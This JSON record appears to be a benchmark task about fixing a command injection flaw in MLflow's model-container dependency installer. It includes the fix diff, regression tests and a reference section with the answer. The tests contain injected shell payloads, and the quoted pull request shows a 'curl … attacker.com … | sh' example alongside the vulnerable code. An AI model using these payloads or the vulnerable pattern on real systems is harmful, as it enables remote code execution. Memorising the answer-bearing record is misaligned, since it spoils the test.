@@ -1,0 +1,243 @@
+{
+  "id": "PYSEC-2026-423",
+  "aliases": [
+    "BIT-mlflow-2025-15379",
+    "CVE-2025-15379",
+    "GHSA-r23q-823p-vmf7"
+  ],
+  "cwes": [
+    "unknown"
+  ],
+  "severity": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H",
+  "package": "mlflow",
+  "repo": {
+    "owner": "mlflow",
+    "name": "mlflow",
+    "url": "https://github.com/mlflow/mlflow"
+  },
+  "base_commit": "226a00569aa30716f765cd7b933f9044cb02b44b",
+  "fix_commit": "361b6f620adf98385c6721e384fb5ef9a30bb05e",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "mlflow/models/container/__init__.py"
+  ],
+  "changed_test_files": [
+    "tests/models/test_container.py"
+  ],
+  "source_patch": "diff --git a/mlflow/models/container/__init__.py b/mlflow/models/container/__init__.py\nindex 62dd047..3a6d271 100644\n--- a/mlflow/models/container/__init__.py\n+++ b/mlflow/models/container/__init__.py\n@@ -8,6 +8,7 @@ To be executed only during the model deployment.\n import logging\n import multiprocessing\n import os\n+import shlex\n import shutil\n import signal\n import sys\n@@ -138,12 +139,18 @@ def _install_model_dependencies_to_env(model_path, env_manager) -> list[str]:\n     env_conf = conf[mlflow.pyfunc.ENV]\n \n     if env_manager == em.LOCAL:\n-        # Install pip dependencies directly into the local environment\n         python_env_config_path = os.path.join(model_path, env_conf[em.VIRTUALENV])\n         python_env = _PythonEnv.from_yaml(python_env_config_path)\n-        deps = \" \".join(python_env.build_dependencies + python_env.dependencies)\n-        deps = deps.replace(\"requirements.txt\", os.path.join(model_path, \"requirements.txt\"))\n-        if Popen([\"bash\", \"-c\", f\"python -m pip install {deps}\"]).wait() != 0:\n+\n+        pip_args = [sys.executable, \"-m\", \"pip\", \"install\"]\n+        for dep in python_env.build_dependencies + python_env.dependencies:\n+            dep_args = shlex.split(dep)\n+            for i, arg in enumerate(dep_args):\n+                if arg == \"requirements.txt\" or arg.endswith(\"/requirements.txt\"):\n+                    dep_args[i] = os.path.join(model_path, \"requirements.txt\")\n+            pip_args.extend(dep_args)\n+\n+        if Popen(pip_args).wait() != 0:\n             raise Exception(\"Failed to install model dependencies.\")\n         return []\n \n",
+  "test_patch": "diff --git a/tests/models/test_container.py b/tests/models/test_container.py\nnew file mode 100644\nindex 0000000..ccddd4b\n--- /dev/null\n+++ b/tests/models/test_container.py\n@@ -0,0 +1,233 @@\n+\"\"\"\n+Tests for mlflow.models.container module.\n+\n+Includes security tests for command injection prevention.\n+\"\"\"\n+\n+import os\n+from unittest import mock\n+\n+import pytest\n+import yaml\n+\n+from mlflow.models.container import _install_model_dependencies_to_env\n+from mlflow.utils import env_manager as em\n+\n+\n+def _create_model_artifact(model_path, dependencies, build_dependencies=None):\n+    \"\"\"Helper to create a minimal model artifact for testing.\"\"\"\n+    with open(os.path.join(model_path, \"MLmodel\"), \"w\") as f:\n+        yaml.dump(\n+            {\n+                \"flavors\": {\n+                    \"python_function\": {\n+                        \"env\": {\"virtualenv\": \"python_env.yaml\"},\n+                        \"loader_module\": \"mlflow.pyfunc.model\",\n+                    }\n+                }\n+            },\n+            f,\n+        )\n+\n+    with open(os.path.join(model_path, \"requirements.txt\"), \"w\") as f:\n+        f.write(\"\")\n+\n+    with open(os.path.join(model_path, \"python_env.yaml\"), \"w\") as f:\n+        yaml.dump(\n+            {\n+                \"python\": \"3.12\",\n+                \"build_dependencies\": build_dependencies or [],\n+                \"dependencies\": dependencies,\n+            },\n+            f,\n+        )\n+\n+\n+def test_command_injection_via_semicolon_blocked(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"numpy; echo INJECTED > /tmp/test_injection_semicolon.txt; #\"],\n+    )\n+\n+    evidence_file = \"/tmp/test_injection_semicolon.txt\"\n+    if os.path.exists(evidence_file):\n+        os.remove(evidence_file)\n+\n+    with pytest.raises(Exception, match=\"Failed to install model dependencies\"):\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+    assert not os.path.exists(evidence_file), \"Command injection via semicolon succeeded!\"\n+\n+\n+def test_command_injection_via_pipe_blocked(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"numpy | echo INJECTED > /tmp/test_injection_pipe.txt\"],\n+    )\n+\n+    evidence_file = \"/tmp/test_injection_pipe.txt\"\n+    if os.path.exists(evidence_file):\n+        os.remove(evidence_file)\n+\n+    with pytest.raises(Exception, match=\"Failed to install model dependencies\"):\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+    assert not os.path.exists(evidence_file), \"Command injection via pipe succeeded!\"\n+\n+\n+def test_command_injection_via_backticks_blocked(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"`echo INJECTED > /tmp/test_injection_backtick.txt`\"],\n+    )\n+\n+    evidence_file = \"/tmp/test_injection_backtick.txt\"\n+    if os.path.exists(evidence_file):\n+        os.remove(evidence_file)\n+\n+    with pytest.raises(Exception, match=\"Failed to install model dependencies\"):\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+    assert not os.path.exists(evidence_file), \"Command injection via backticks succeeded!\"\n+\n+\n+def test_command_injection_via_dollar_parens_blocked(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"$(echo INJECTED > /tmp/test_injection_dollar.txt)\"],\n+    )\n+\n+    evidence_file = \"/tmp/test_injection_dollar.txt\"\n+    if os.path.exists(evidence_file):\n+        os.remove(evidence_file)\n+\n+    with pytest.raises(Exception, match=\"Failed to install model dependencies\"):\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+    assert not os.path.exists(evidence_file), \"Command injection via $() succeeded!\"\n+\n+\n+def test_command_injection_via_ampersand_blocked(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"numpy && echo INJECTED > /tmp/test_injection_ampersand.txt\"],\n+    )\n+\n+    evidence_file = \"/tmp/test_injection_ampersand.txt\"\n+    if os.path.exists(evidence_file):\n+        os.remove(evidence_file)\n+\n+    with pytest.raises(Exception, match=\"Failed to install model dependencies\"):\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+    assert not os.path.exists(evidence_file), \"Command injection via && succeeded!\"\n+\n+\n+def test_legitimate_package_install(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"pip\"],\n+        build_dependencies=[],\n+    )\n+\n+    result = _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+    assert result == []\n+\n+\n+def test_requirements_file_reference(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"-r requirements.txt\"],\n+        build_dependencies=[\"pip\"],\n+    )\n+\n+    with open(os.path.join(model_path, \"requirements.txt\"), \"w\") as f:\n+        f.write(\"# empty requirements\\n\")\n+\n+    result = _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+    assert result == []\n+\n+\n+def test_requirements_path_replacement(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"-r requirements.txt\"],\n+    )\n+\n+    with open(os.path.join(model_path, \"requirements.txt\"), \"w\") as f:\n+        f.write(\"six\\n\")\n+\n+    with mock.patch(\"mlflow.models.container.Popen\") as mock_popen:\n+        mock_popen.return_value.wait.return_value = 0\n+\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+        call_args = mock_popen.call_args[0][0]\n+        assert isinstance(call_args, list), \"Should use list args, not shell string\"\n+\n+        assert \"-r\" in call_args\n+        req_index = call_args.index(\"-r\")\n+        req_path = call_args[req_index + 1]\n+        assert req_path == os.path.join(model_path, \"requirements.txt\")\n+\n+\n+def test_no_shell_execution(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"pip\"],\n+    )\n+\n+    with mock.patch(\"mlflow.models.container.Popen\") as mock_popen:\n+        mock_popen.return_value.wait.return_value = 0\n+\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+        call_args = mock_popen.call_args\n+        assert isinstance(call_args[0][0], list)\n+        assert call_args[1].get(\"shell\") is not True\n+\n+\n+def test_build_dependencies_processed(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"pip\"],\n+        build_dependencies=[\"setuptools\", \"wheel\"],\n+    )\n+\n+    with mock.patch(\"mlflow.models.container.Popen\") as mock_popen:\n+        mock_popen.return_value.wait.return_value = 0\n+\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+        call_args = mock_popen.call_args[0][0]\n+        assert \"setuptools\" in call_args\n+        assert \"wheel\" in call_args\n+        assert \"pip\" in call_args\n+\n+\n+def test_package_name_with_requirements_substring_not_modified(tmp_path):\n+    model_path = str(tmp_path)\n+    _create_model_artifact(\n+        model_path,\n+        dependencies=[\"my-requirements.txt-parser\", \"requirements.txt-tools\"],\n+    )\n+\n+    with mock.patch(\"mlflow.models.container.Popen\") as mock_popen:\n+        mock_popen.return_value.wait.return_value = 0\n+\n+        _install_model_dependencies_to_env(model_path, env_manager=em.LOCAL)\n+\n+        call_args = mock_popen.call_args[0][0]\n+        assert \"my-requirements.txt-parser\" in call_args\n+        assert \"requirements.txt-tools\" in call_args\n+        assert not any(model_path in arg for arg in call_args if \"parser\" in arg or \"tools\" in arg)\n",
+  "summary": "MLflow Command Injection vulnerability",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `mlflow` has a security vulnerability (unknown). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.models.test_container::test_build_dependencies_processed",
+    "tests.models.test_container::test_command_injection_via_ampersand_blocked",
+    "tests.models.test_container::test_command_injection_via_backticks_blocked",
+    "tests.models.test_container::test_command_injection_via_dollar_parens_blocked",
+    "tests.models.test_container::test_command_injection_via_pipe_blocked",
+    "tests.models.test_container::test_command_injection_via_semicolon_blocked",
+    "tests.models.test_container::test_package_name_with_requirements_substring_not_modified",
+    "tests.models.test_container::test_requirements_path_replacement"
+  ],
+  "p2p_tests": [
+    "tests.models.test_container::test_legitimate_package_install",
+    "tests.models.test_container::test_no_shell_execution",
+    "tests.models.test_container::test_requirements_file_reference"
+  ],
+  "test_files": [
+    "tests/models/test_container.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 3,
+  "n_after_pass": 11,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "alembic==1.20.1",
+    "annotated-doc==0.0.6",
+    "annotated-types==0.8.0",
+    "anyio==4.16.0",
+    "backports.asyncio.runner==1.2.0",
+    "blinker==1.9.0",
+    "cachetools==6.2.6",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cloudpickle==3.1.2",
+    "contourpy==1.3.2",
+    "cryptography==46.0.7",
+    "cycler==0.12.1",
+    "databricks-sdk==0.166.0",
+    "docker==7.2.0",
+    "exceptiongroup==1.3.1",
+    "fastapi==0.162.5",
+    "Flask==3.1.3",
+    "flask-cors==6.0.5",
+    "fonttools==4.65.0",
+    "freezegun==1.5.5",
+    "gitdb==4.0.12",
+    "GitPython==3.2.1",
+    "google-auth==2.62.2",
+    "graphene==3.4.3",
+    "graphql-core==3.2.14",
+    "graphql-relay==3.2.0",
+    "greenlet==3.5.6",
+    "gunicorn==23.0.0",
+    "h11==0.16.0",
+    "huey==2.6.0",
+    "idna==3.20",
+    "importlib_metadata==8.9.0",
+    "iniconfig==2.3.1",
+    "itsdangerous==2.2.0",
+    "Jinja2==3.1.6",
+    "joblib==1.6.0",
+    "kiwisolver==1.5.1",
+    "Mako==1.4.3",
+    "MarkupSafe==3.0.4",
+    "matplotlib==3.10.9",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "numpy==2.2.6",
+    "opentelemetry-api==1.45.2",
+    "opentelemetry-proto==1.45.2",
+    "opentelemetry-sdk==1.45.2",
+    "opentelemetry-semantic-conventions==0.66b2",
+    "packaging==25.0",
+    "pandas==2.3.3",
+    "pillow==12.3.0",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "protobuf==6.33.6",
+    "pyarrow==22.0.0",
+    "pyasn1==0.6.5",
+    "pyasn1_modules==0.4.2",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic_core==2.50.4",
+    "Pygments==2.21.0",
+    "pyparsing==3.3.3",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==2.9.0.post0",
+    "python-dotenv==1.2.4",
+    "pytz==2026.6",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "scikit-learn==1.7.2",
+    "scipy==1.15.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "smmap==5.0.3",
+    "SQLAlchemy==2.0.57",
+    "sqlparse==0.6.1",
+    "starlette==1.7.0",
+    "threadpoolctl==3.8.0",
+    "tomli==2.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "uvicorn==0.54.0",
+    "Werkzeug==3.1.9",
+    "wheel==0.46.3",
+    "zipp==4.1.2"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "PYSEC-2026-423",
+      "summary": "MLflow Command Injection vulnerability",
+      "details": "A command injection vulnerability exists in MLflow's model serving container initialization code, specifically in the `_install_model_dependencies_to_env()` function. When deploying a model with `env_manager=LOCAL`, MLflow reads dependency specifications from the model artifact's `python_env.yaml` file and directly interpolates them into a shell command without sanitization. This allows an attacker to supply a malicious model artifact and achieve arbitrary command execution on systems that deploy the model. The vulnerability affects versions 3.8.0 and is fixed in version 3.8.1.",
+      "aliases": [
+        "BIT-mlflow-2025-15379",
+        "CVE-2025-15379",
+        "GHSA-r23q-823p-vmf7"
+      ],
+      "published": "2026-06-29T11:50:45.390530Z",
+      "modified": "2026-07-01T20:22:58.350388Z",
+      "severity": null,
+      "cwe_ids": [],
+      "affected": [
+        {
+          "package": "mlflow",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.8.1"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2025-15379"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/commit/361b6f620adf98385c6721e384fb5ef9a30bb05e"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mlflow/mlflow/commit/a22ce7157f646bdce4c95106fc38ccc9ca289205"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/mlflow/mlflow"
+        },
+        {
+          "type": "WEB",
+          "url": "https://huntr.com/bounties/dc9c1c20-7879-4050-87df-4d095fe5ca75"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://pypi.org/project/mlflow"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://github.com/advisories/GHSA-r23q-823p-vmf7"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-423",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "361b6f620adf98385c6721e384fb5ef9a30bb05e",
+      "authored_at": "2025-12-24T01:18:02-08:00",
+      "committed_at": "2025-12-24T17:18:02+08:00",
+      "message": "fix(security): prevent command injection via malicious model artifacts (#19583)\n\nSigned-off-by: Cole Murray <<email>>",
+      "url": "https://github.com/mlflow/mlflow/commit/361b6f620adf98385c6721e384fb5ef9a30bb05e"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 19583,
+        "url": "https://github.com/mlflow/mlflow/pull/19583",
+        "title": "fix(security): prevent command injection via malicious model artifacts",
+        "body": "### Related Issues/PRs\r\n\r\nhttps://github.com/mlflow/mlflow/issues/19582\r\n\r\n### What changes are proposed in this pull request?\r\n\r\nFix command injection vulnerability in `_install_model_dependencies_to_env()` where dependency specifications from `python_env.yaml` were directly interpolated into a shell command without sanitization.\r\n\r\n**Vulnerability Details:**\r\n- **File**: `mlflow/models/container/__init__.py`, line 146\r\n- **CWE**: CWE-78 (Improper Neutralization of Special Elements used in an OS Command)\r\n- **Severity**: High (CVSS 3.1: 8.8)\r\n\r\nAn attacker who can supply a malicious model artifact could achieve arbitrary command execution by including shell metacharacters in the dependency list of `python_env.yaml`. For example:\r\n\r\n```yaml\r\ndependencies:\r\n  - \"numpy; curl https://attacker.com/malware.sh | sh; #\"\r\n```\r\n\r\nWhen deployed with `env_manager=LOCAL`, this would execute the injected shell commands with the privileges of the serving container.\r\n\r\n**Fix:**\r\n- Replace shell execution with subprocess list arguments\r\n- Use `shlex.split()` to properly parse dependency strings like `-r requirements.txt`\r\n- Use `sys.executable` instead of hardcoded `python`\r\n- Only replace `requirements.txt` when it's an exact match or path suffix (not when it's part of a package name)\r\n\r\n**Before (vulnerable):**\r\n```python\r\ndeps = \" \".join(python_env.build_dependencies + python_env.dependencies)\r\ndeps = deps.replace(\"requirements.txt\", os.path.join(model_path, \"requirements.txt\"))\r\nPopen([\"bash\", \"-c\", f\"python -m pip install {deps}\"])\r\n```\r\n\r\n**After (safe):**\r\n```python\r\npip_args = [sys.executable, \"-m\", \"pip\", \"install\"]\r\nfor dep in python_env.build_dependencies + python_env.dependencies:\r\n    dep_args = shlex.split(dep)\r\n    for i, arg in enumerate(dep_args):\r\n        if arg == \"requirements.txt\" or arg.endswith(\"/requirements.txt\"):\r\n            dep_args[i] = os.path.join(model_path, \"requirements.txt\")\r\n    pip_args.extend(dep_args)\r\nPopen(pip_args)\r\n```\r\n\r\n### How is this PR tested?\r\n\r\n- [ ] Existing unit/integration tests\r\n- [x] New unit/integration tests\r\n- [x] Manual tests\r\n\r\nAdded comprehensive test suite (`tests/models/test_container.py`) with 11 test cases:\r\n- `test_command_injection_via_semicolon_blocked` - Tests `;` injection\r\n- `test_command_injection_via_pipe_blocked` - Tests `|` injection\r\n- `test_command_injection_via_backticks_blocked` - Tests backtick injection\r\n- `test_command_injection_via_dollar_parens_blocked` - Tests `$()` injection\r\n- `test_command_injection_via_ampersand_blocked` - Tests `&&` injection\r\n- `test_legitimate_package_install` - Verifies normal packages still work\r\n- `test_requirements_file_reference` - Verifies `-r requirements.txt` works\r\n- `test_requirements_path_replacement` - Verifies path replacement\r\n- `test_no_shell_execution` - Verifies subprocess uses list args, not shell\r\n- `test_build_dependencies_processed` - Verifies build deps are included\r\n- `test_package_name_with_requirements_substring_not_modified` - Verifies package names like `my-requirements.txt-parser` are not incorrectly modified\r\n\r\nAll tests pass.\r\n\r\n### Does this PR require documentation update?\r\n\r\n- [x] No. You can skip the rest of this section.\r\n- [ ] Yes. I've updated:\r\n  - [ ] Examples\r\n  - [ ] API references\r\n  - [ ] Instructions\r\n\r\n### Release Notes\r\n\r\n#### Is this a user-facing change?\r\n\r\n- [ ] No. You can skip the rest of this section.\r\n- [x] Yes. Give a description of this change to be included in the release notes for MLflow users.\r\n\r\n**Security fix**: Fixed command injection vulnerability in model container initialization. Malicious model artifacts could previously execute arbitrary shell commands during deployment when using `env_manager=LOCAL`. Users who deploy untrusted models should upgrade immediately.\r\n\r\n#### What component(s), interfaces, languages, and integrations does this PR affect?\r\n\r\nComponents\r\n\r\n- [ ] `area/tracking`: Tracking Service, tracking client APIs, autologging\r\n- [x] `area/models`: MLmodel format, model serialization/deserialization, flavors\r\n- [ ] `area/model-registry`: Model Registry service, APIs, and the fluent client calls for Model Registry\r\n- [x] `area/scoring`: MLflow Model server, model deployment tools, Spark UDFs\r\n- [ ] `area/evaluation`: MLflow model evaluation features, evaluation metrics, and evaluation workflows\r\n- [ ] `area/gateway`: MLflow AI Gateway client APIs, server, and third-party integrations\r\n- [ ] `area/prompts`: MLflow prompt engineering features, prompt templates, and prompt management\r\n- [ ] `area/tracing`: MLflow Tracing features, tracing APIs, and LLM tracing functionality\r\n- [ ] `area/projects`: MLproject format, project running backends\r\n- [ ] `area/uiux`: Front-end, user experience, plotting, JavaScript, JavaScript dev server\r\n- [ ] `area/build`: Build and test infrastructure for MLflow\r\n- [ ] `area/docs`: MLflow documentation pages\r\n\r\n<a name=\"release-note-category\"></a>\r\n\r\n#### How should the PR be classified in the release notes? Choose one:\r\n\r\n- [ ] `rn/none` - No description will be included. The PR will be mentioned only by the PR number in the \"Small Bugfixes and Documentation Updates\" section\r\n- [ ] `rn/breaking-change` - The PR will be mentioned in the \"Breaking Changes\" section\r\n- [ ] `rn/feature` - A new user-facing feature worth mentioning in the release notes\r\n- [x] `rn/bug-fix` - A user-facing bug fix worth mentioning in the release notes\r\n- [ ] `rn/documentation` - A user-facing documentation change worth mentioning in the release notes\r\n\r\n#### Should this PR be included in the next patch release?\r\n\r\n- [x] Yes (this PR will be cherry-picked and included in the next patch release)\r\n- [ ] No (this PR will be included in the next minor release)\r\n\r\nThis is a security fix and should be included in the next patch release to protect users deploying untrusted models.\r\n",
+        "merged_at": "2025-12-24T09:18:03Z",
+        "merge_commit_sha": "361b6f620adf98385c6721e384fb5ef9a30bb05e"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T02:35:39+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
